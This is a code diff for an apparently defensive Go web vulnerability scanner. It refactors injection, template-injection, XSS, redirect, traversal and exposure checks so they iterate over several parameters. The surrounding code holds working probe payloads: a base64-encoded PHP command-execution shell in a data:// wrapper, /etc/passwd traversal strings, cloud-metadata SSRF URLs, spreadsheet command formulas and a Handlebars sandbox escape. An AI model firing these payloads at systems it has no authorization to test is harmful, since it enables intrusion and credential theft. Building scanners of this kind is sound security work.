@@ -182,7 +182,7 @@ func (s *Scanner) checkJWTKIDInjection(target string, client *http.Client) []Fin
 func (s *Scanner) checkOAuthCSRF(target string, client *http.Client) []Finding {
 	oauthPaths := []string{"/oauth/authorize", "/oauth2/authorize", "/auth/oauth", "/connect/authorize", "/login/oauth"}
 	for _, p := range oauthPaths {
-		u := strings.TrimRight(target, "/") + p
+		u := targetBase(target) + p
 		resp, err := client.Get(u)
 		if err != nil {
 			continue
@@ -225,7 +225,7 @@ func (s *Scanner) checkOAuthOpenRedirect(target string, client *http.Client) []F
 	oauthPaths := []string{"/oauth/authorize", "/oauth2/authorize", "/auth/oauth"}
 	attacker := "https://evil.example.com/callback"
 	for _, p := range oauthPaths {
-		u := strings.TrimRight(target, "/") + p +
+		u := targetBase(target) + p +
 			"?response_type=code&client_id=test&redirect_uri=" + url.QueryEscape(attacker)
 		resp, err := client.Get(u)
 		if err != nil {
@@ -265,10 +265,16 @@ func (s *Scanner) checkOAuthOpenRedirect(target string, client *http.Client) []F
 // ============================================================
 
 func (s *Scanner) checkLDAPInjection(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"user"}, func(param string) []Finding {
+		return s.checkLDAPInjectionParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkLDAPInjectionParam(target string, client *http.Client, param string) []Finding {
 	payloads := []string{"*)(uid=*))(|(uid=*", "admin)(&)", "*)(objectClass=*"}
 	errorSignals := []string{"ldap_search", "LDAP error", "invalid filter", "javax.naming", "LDAPException"}
 	for _, p := range payloads {
-		testURL := injectParam(target, "user", p)
+		testURL := injectParam(target, param, p)
 		body, resp, err := doGet(client, testURL)
 		if err != nil {
 			continue
@@ -282,7 +288,7 @@ func (s *Scanner) checkLDAPInjection(target string, client *http.Client) []Findi
 					CVSS:       7.5,
 					Confidence: ConfidenceHigh,
 					URL:        testURL,
-					Parameter:  "user",
+					Parameter:  param,
 					Payload:    p,
 					Evidence:   fmt.Sprintf("LDAP error signal in response: %q", sig),
 					Description: "LDAP Injection: user-supplied input is concatenated into an LDAP filter without escaping, " +
@@ -396,9 +402,15 @@ func (s *Scanner) checkMassAssignment(target string, client *http.Client) []Find
 // ============================================================
 
 func (s *Scanner) checkSSTITwig(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkSSTITwigParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkSSTITwigParam(target string, client *http.Client, param string) []Finding {
 	payload := "{{1291*1291}}"
 	expected := "1666681"
-	testURL := injectParam(target, "q", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
 		cves := LookupCVEs("ssti-twig", s.CVEDBPath)
@@ -408,7 +420,7 @@ func (s *Scanner) checkSSTITwig(target string, client *http.Client) []Finding {
 			CVSS:       9.8,
 			Confidence: ConfidenceHigh,
 			URL:        testURL,
-			Parameter:  "q",
+			Parameter:  param,
 			Payload:    payload,
 			Evidence:   fmt.Sprintf("Twig expression evaluated: %q → %q", payload, expected),
 			Description: "Server-Side Template Injection (Twig/PHP): template expressions are evaluated server-side. " +
@@ -430,9 +442,15 @@ func (s *Scanner) checkSSTITwig(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkSSTIVelocity(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkSSTIVelocityParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkSSTIVelocityParam(target string, client *http.Client, param string) []Finding {
 	payload := "#set($x=1291*1291)${x}"
 	expected := "1666681"
-	testURL := injectParam(target, "q", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
 		cves := LookupCVEs("ssti-velocity", s.CVEDBPath)
@@ -442,7 +460,7 @@ func (s *Scanner) checkSSTIVelocity(target string, client *http.Client) []Findin
 			CVSS:       9.8,
 			Confidence: ConfidenceHigh,
 			URL:        testURL,
-			Parameter:  "q",
+			Parameter:  param,
 			Payload:    payload,
 			Evidence:   fmt.Sprintf("Velocity expression evaluated: %q → %q", payload, expected),
 			Description: "SSTI in Apache Velocity: template expressions are evaluated. " +
@@ -464,8 +482,14 @@ func (s *Scanner) checkSSTIVelocity(target string, client *http.Client) []Findin
 }
 
 func (s *Scanner) checkSSTIHandlebars(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkSSTIHandlebarsParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkSSTIHandlebarsParam(target string, client *http.Client, param string) []Finding {
 	payload := "{{#with 'constructor'}}{{#with split as |a|}}{{a.pop}}{{/with}}{{/with}}"
-	testURL := injectParam(target, "q", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && (strings.Contains(body, "function") || strings.Contains(body, "native code")) {
 		cves := LookupCVEs("ssti-handlebars", s.CVEDBPath)
@@ -475,7 +499,7 @@ func (s *Scanner) checkSSTIHandlebars(target string, client *http.Client) []Find
 			CVSS:       9.8,
 			Confidence: ConfidenceMedium,
 			URL:        testURL,
-			Parameter:  "q",
+			Parameter:  param,
 			Payload:    payload,
 			Evidence:   truncate(body, 200),
 			Description: "SSTI in Handlebars.js: template helpers bypass sandbox and expose JavaScript runtime objects. " +
@@ -567,9 +591,15 @@ func (s *Scanner) checkNoSQLMongoDB(target string, client *http.Client) []Findin
 }
 
 func (s *Scanner) checkSpringELInjection(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"name"}, func(param string) []Finding {
+		return s.checkSpringELInjectionParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkSpringELInjectionParam(target string, client *http.Client, param string) []Finding {
 	payload := "${1291*1291}"
 	expected := "1666681"
-	testURL := injectParam(target, "name", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
 		cves := LookupCVEs("spring-el-injection", s.CVEDBPath)
@@ -579,7 +609,7 @@ func (s *Scanner) checkSpringELInjection(target string, client *http.Client) []F
 			CVSS:       9.8,
 			Confidence: ConfidenceHigh,
 			URL:        testURL,
-			Parameter:  "name",
+			Parameter:  param,
 			Payload:    payload,
 			Evidence:   "Spring EL expression ${1291*1291} evaluated to " + expected,
 			Description: "Spring Expression Language (SpEL) injection: user input is evaluated as a SpEL expression, " +
@@ -608,7 +638,7 @@ func (s *Scanner) checkSpringELInjection(target string, client *http.Client) []F
 func (s *Scanner) checkGitExposure(target string, client *http.Client) []Finding {
 	paths := []string{"/.git/HEAD", "/.git/config", "/.git/COMMIT_EDITMSG", "/.git/index"}
 	for _, p := range paths {
-		u := strings.TrimRight(target, "/") + p
+		u := targetBase(target) + p
 		body, resp, err := doGet(client, u)
 		if err != nil || resp == nil || resp.StatusCode != 200 {
 			continue
@@ -629,7 +659,7 @@ func (s *Scanner) checkGitExposure(target string, client *http.Client) []Finding
 					"Nginx: location ~ /\\.git { deny all; } Apache: Deny from all in <Directory .git>. " +
 					"Rotate all credentials found in repository history.",
 				PoC: fmt.Sprintf("git clone --no-checkout '%s/.git' /tmp/repo-dump\n"+
-					"cd /tmp/repo-dump && git checkout .", strings.TrimRight(target, "/")),
+					"cd /tmp/repo-dump && git checkout .", targetBase(target)),
 				ExploitSteps: []string{
 					"1. Confirm: GET /.git/HEAD — should return 'ref: refs/heads/main'",
 					"2. Use git-dumper or GitHack to reconstruct full repository",
@@ -647,7 +677,7 @@ func (s *Scanner) checkGitExposure(target string, client *http.Client) []Finding
 func (s *Scanner) checkEnvFileExposure(target string, client *http.Client) []Finding {
 	paths := []string{"/.env", "/.env.local", "/.env.production", "/.env.backup", "/config/.env", "/app/.env"}
 	for _, p := range paths {
-		u := strings.TrimRight(target, "/") + p
+		u := targetBase(target) + p
 		body, resp, err := doGet(client, u)
 		if err != nil || resp == nil || resp.StatusCode != 200 {
 			continue
@@ -695,7 +725,7 @@ func (s *Scanner) checkBackupFileExposure(target string, client *http.Client) []
 	base := strings.TrimSuffix(path, "/")
 	extensions := []string{".bak", ".old", ".backup", ".orig", ".copy", ".tmp", "~", ".swp"}
 	for _, ext := range extensions {
-		testURL := strings.TrimRight(target, "/") + base + ext
+		testURL := targetBase(target) + base + ext
 		body, resp, err := doGet(client, testURL)
 		if err != nil || resp == nil || resp.StatusCode != 200 {
 			continue
@@ -730,7 +760,7 @@ func (s *Scanner) checkCloudMetadata(target string, client *http.Client) []Findi
 		"http://metadata.google.internal/computeMetadata/v1/?recursive=true",
 		"http://169.254.169.254/metadata/instance?api-version=2021-02-01",
 	}
-	ssrfParams := []string{"url", "redirect", "target", "dest", "path", "uri", "src", "fetch", "load", "api"}
+	ssrfParams := paramsOr(target, "url", "redirect", "target", "dest", "path", "uri", "src", "fetch", "load", "api")
 	for _, param := range ssrfParams {
 		for _, metaURL := range metadataURLs {
 			testURL := injectParam(target, param, metaURL)
@@ -833,7 +863,7 @@ func (s *Scanner) checkTomcatPathConfusion(target string, client *http.Client) [
 		"/;param=value/WEB-INF/",
 	}
 	for _, p := range paths {
-		u := strings.TrimRight(target, "/") + p
+		u := targetBase(target) + p
 		body, resp, err := doGet(client, u)
 		if err != nil || resp == nil {
 			continue
@@ -882,7 +912,7 @@ func (s *Scanner) checkNginxAliasTraversal(target string, client *http.Client) [
 		"/img../etc/passwd",
 	}
 	for _, p := range paths {
-		u := strings.TrimRight(target, "/") + p
+		u := targetBase(target) + p
 		body, resp, err := doGet(client, u)
 		if err != nil || resp == nil {
 			continue
@@ -1232,7 +1262,7 @@ func (s *Scanner) checkPHPLFIWrapper(target string, client *http.Client) []Findi
 		"php://filter/read=string.toupper/resource=/etc/passwd",
 		"data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+",
 	}
-	params := []string{"page", "file", "path", "template", "include", "module", "lang"}
+	params := paramsOr(target, "page", "file", "path", "template", "include", "module", "lang")
 	for _, param := range params {
 		for _, wrapper := range wrappers {
 			testURL := injectParam(target, param, wrapper)
@@ -1370,7 +1400,7 @@ func (s *Scanner) checkUsernameEnumTiming(target string, client *http.Client) []
 	validUser := "admin"
 	invalidUser := "zzz_nonexistent_user_xyz_9999"
 	for _, p := range userPaths {
-		u := strings.TrimRight(target, "/") + p
+		u := targetBase(target) + p
 		times := make([]int64, 0, 6)
 		bodies := make([]string, 0, 6)
 		var lastResp *http.Response
@@ -1480,15 +1510,23 @@ func (s *Scanner) checkBusinessLogicNegative(target string, client *http.Client)
 }
 
 func (s *Scanner) checkXSSPolyglot(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkXSSPolyglotParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkXSSPolyglotParam(target string, client *http.Client, param string) []Finding {
 	polyglot := "jaVasCript:/*-/*`/*`/*'/*\"/**/(/* */onerror=alert('xss') )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert('xss')//>"
-	testURL := injectParam(target, "q", polyglot)
+	testURL := injectParam(target, param, polyglot)
 	body, resp, err := doGet(client, testURL)
 	if err != nil {
 		return nil
 	}
-	indicators := []string{"onerror=alert", "onload=alert", "javascript:", "sVg/oNloAd"}
+	// Only the polyglot's <svg> tag coming back unencoded executes; the
+	// javascript:/onerror text alone is harmless once < and > are encoded.
+	indicators := []string{"<svg/onload=alert("}
 	for _, ind := range indicators {
-		if strings.Contains(strings.ToLower(body), strings.ToLower(ind)) {
+		if rendersHTML(resp) && strings.Contains(strings.ToLower(body), ind) {
 			cves := LookupCVEs("xss-reflected", s.CVEDBPath)
 			return []Finding{withRaw(resp, body, Finding{
 				CheckName:  "xss-polyglot",
@@ -1496,7 +1534,7 @@ func (s *Scanner) checkXSSPolyglot(target string, client *http.Client) []Finding
 				CVSS:       7.4,
 				Confidence: ConfidenceHigh,
 				URL:        testURL,
-				Parameter:  "q",
+				Parameter:  param,
 				Payload:    polyglot,
 				Evidence:   fmt.Sprintf("XSS polyglot indicator %q reflected unencoded", ind),
 				Description: "XSS polyglot payload reflected: a polyglot XSS payload combining multiple bypass techniques " +
@@ -1514,20 +1552,26 @@ func (s *Scanner) checkXSSPolyglot(target string, client *http.Client) []Finding
 }
 
 func (s *Scanner) checkHTMLInjection(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkHTMLInjectionParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkHTMLInjectionParam(target string, client *http.Client, param string) []Finding {
 	payload := `<h1>HTMLinjected</h1><a href="https://evil.example.com">click</a>`
-	testURL := injectParam(target, "q", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err != nil {
 		return nil
 	}
-	if strings.Contains(body, "HTMLinjected") && strings.Contains(body, "<h1>") {
+	if rendersHTML(resp) && strings.Contains(body, "<h1>HTMLinjected</h1>") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:  "html-injection",
 			Severity:   SeverityMedium,
 			CVSS:       5.4,
 			Confidence: ConfidenceHigh,
 			URL:        testURL,
-			Parameter:  "q",
+			Parameter:  param,
 			Payload:    payload,
 			Evidence:   "HTML tags reflected and rendered in response body",
 			Description: "HTML injection: user-supplied HTML is reflected in the response without encoding, " +
@@ -1542,6 +1586,12 @@ func (s *Scanner) checkHTMLInjection(target string, client *http.Client) []Findi
 }
 
 func (s *Scanner) checkFormulaInjection(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"name"}, func(param string) []Finding {
+		return s.checkFormulaInjectionParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkFormulaInjectionParam(target string, client *http.Client, param string) []Finding {
 	// CSV/spreadsheet formula injection
 	payloads := []string{
 		"=CMD|' /C calc'!A0",
@@ -1551,7 +1601,7 @@ func (s *Scanner) checkFormulaInjection(target string, client *http.Client) []Fi
 		"-2+3+cmd|' /C calc'!A0",
 	}
 	for _, p := range payloads {
-		testURL := injectParam(target, "name", p)
+		testURL := injectParam(target, param, p)
 		body, resp, err := doGet(client, testURL)
 		if err != nil || resp == nil {
 			continue
@@ -1565,7 +1615,7 @@ func (s *Scanner) checkFormulaInjection(target string, client *http.Client) []Fi
 				CVSS:       5.0,
 				Confidence: ConfidenceMedium,
 				URL:        testURL,
-				Parameter:  "name",
+				Parameter:  param,
 				Payload:    p,
 				Evidence:   "Formula injection payload reflected in response (potential CSV export context)",
 				Description: "CSV/Formula injection: user-controlled data containing formula prefixes (=, +, -, @) " +
@@ -1641,7 +1691,7 @@ func (s *Scanner) checkOpenRedirectProtocol(target string, client *http.Client) 
 		"https:evil.example.com",
 		"javascript://evil.example.com/%0Aalert(1)",
 	}
-	params := []string{"next", "url", "redirect", "return", "returnTo", "goto", "redir", "dest"}
+	params := paramsOr(target, "next", "url", "redirect", "return", "returnTo", "goto", "redir", "dest")
 	for _, param := range params {
 		for _, payload := range payloads {
 			testURL := injectParam(target, param, payload)
@@ -1684,7 +1734,7 @@ func (s *Scanner) checkPathTraversalEncoded(target string, client *http.Client) 
 		"....//....//etc/passwd",
 		"..;/..;/etc/passwd",
 	}
-	params := []string{"file", "path", "page", "doc", "template", "include"}
+	params := paramsOr(target, "file", "path", "page", "doc", "template", "include")
 	for _, param := range params {
 		for _, payload := range encodings {
 			testURL := injectParam(target, param, payload)
